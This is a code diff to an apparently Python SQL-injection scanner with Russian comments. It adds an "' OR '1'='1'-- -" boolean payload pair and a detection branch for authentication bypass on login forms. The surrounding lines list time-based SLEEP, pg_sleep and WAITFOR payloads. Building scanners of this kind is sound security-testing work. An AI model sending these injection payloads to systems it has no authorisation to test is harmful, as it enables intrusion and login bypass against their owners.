@@ -42,7 +42,8 @@ ERROR_RE = {k: re.compile(v, re.I) for k, v in ERRORS.items()}
 
 # неразрушающие пейлоады (только чтение/синтаксис, без изменения данных)
 QUOTES = ["'", '"', "')", "';", "`", "\\"]
-TRUE_FALSE = [("'||'1'='1", "'||'1'='2"), ("' AND '1'='1", "' AND '1'='2"), (" AND 1=1", " AND 1=2")]
+TRUE_FALSE = [("' OR '1'='1'-- -", "' OR '1'='2'-- -"), ("'||'1'='1", "'||'1'='2"),
+              ("' AND '1'='1", "' AND '1'='2"), (" AND 1=1", " AND 1=2")]
 TIME_PAYLOADS = [
     "' AND SLEEP({})-- -", "' OR SLEEP({})-- -", "\" AND SLEEP({})-- -",
     " AND SLEEP({})", "';SELECT pg_sleep({})-- -", "';WAITFOR DELAY '0:0:{}'-- -",
@@ -250,9 +251,16 @@ def probe_boolean(send, field, base):
             continue
         sim_true = similarity(base["text"], rt["text"])
         sim_false = similarity(base["text"], rf["text"])
+        # (а) извлечение данных: true-условие возвращает почти базовую страницу, false — заметно иную
         if sim_true >= 0.95 and sim_true - sim_false >= 0.1 and rt["status"] == base["status"]:
             return {"param": field, "test": "boolean_blind", "payload": true_p, "confidence": "средняя",
                     "evidence": f"sim(true)={sim_true:.2f}, sim(false)={sim_false:.2f}"}
+        # (б) ветвление/обход аутентификации (форма логина): true и false дают РАЗНЫЕ ответы —
+        # смена кода (редирект на аккаунт) или заметная разница в длине тела
+        sim_tf = similarity(rt["text"], rf["text"])
+        if sim_tf <= 0.9 and (rt["status"] != rf["status"] or abs(rt["len"] - rf["len"]) > 200):
+            return {"param": field, "test": "boolean_blind", "payload": true_p, "confidence": "средняя",
+                    "evidence": f"true и false дают разные ответы: sim={sim_tf:.2f}, статус {rt['status']}/{rf['status']}, длина {rt['len']}/{rf['len']}"}
     return None
 
 
